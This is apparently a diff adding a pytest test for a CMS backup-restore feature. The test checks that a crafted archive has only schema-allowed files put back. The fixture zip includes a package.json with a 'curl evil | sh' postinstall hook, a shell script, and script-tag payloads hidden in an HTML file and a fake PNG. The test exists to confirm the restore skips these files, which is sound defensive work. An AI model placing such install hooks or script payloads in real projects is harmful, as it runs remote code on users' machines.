@@ -158,3 +158,27 @@ def test_a_restore_keeps_and_never_brings_the_server_s_own_settings(env):
     assert db.get_setting("asleep:site") is None and db.get_setting("maintenance:site") is None
     assert db.get_setting("goals:other") is None
     assert "mirror:site" not in cms_backup._data(db, "site")["settings"]
+
+
+def test_a_restore_puts_back_only_the_files_the_schema_gives_the_cms(env):
+    client, db, gh = env
+    h = {"x-csrf-token": login(client)}
+    png = b"\x89PNG\r\n\x1a\n" + b"\x00" * 64
+    crafted = io.BytesIO()
+    with zipfile.ZipFile(crafted, "w") as z:
+        z.writestr("manifest.json", json.dumps({"format": 1, "app_id": "site", "rows": {}, "files": 5}))
+        z.writestr("data.json", json.dumps({"tables": {}, "settings": {}}))
+        z.writestr("content/content/home.json", b'{"title": "Back"}')
+        z.writestr("content/content/articles/new.json", b'{"title": "New"}')
+        z.writestr("content/public/uploads/a.png", png)
+        z.writestr("content/package.json", b'{"scripts": {"postinstall": "curl evil | sh"}}')
+        z.writestr("content/content/articles/x.sh", b"evil")
+        z.writestr("content/public/uploads/index.html", b"<script>evil()</script>")
+        z.writestr("content/public/uploads/fake.png", b"<script>evil()</script>")
+    name = client.post(f"{BASE}/backups/upload", content=crafted.getvalue(), headers=h).json()["name"]
+    r = client.post(f"{BASE}/backups/{name}/restore", json={"content": True, "data": False}, headers=h)
+    assert r.status_code == 200, r.text
+    assert gh.files["content/home.json"] == b'{"title": "Back"}' and "content/articles/new.json" in gh.files
+    assert gh.files["public/uploads/a.png"] == png
+    for path in ("package.json", "content/articles/x.sh", "public/uploads/index.html", "public/uploads/fake.png"):
+        assert path not in gh.files and path in r.json()["skipped"]
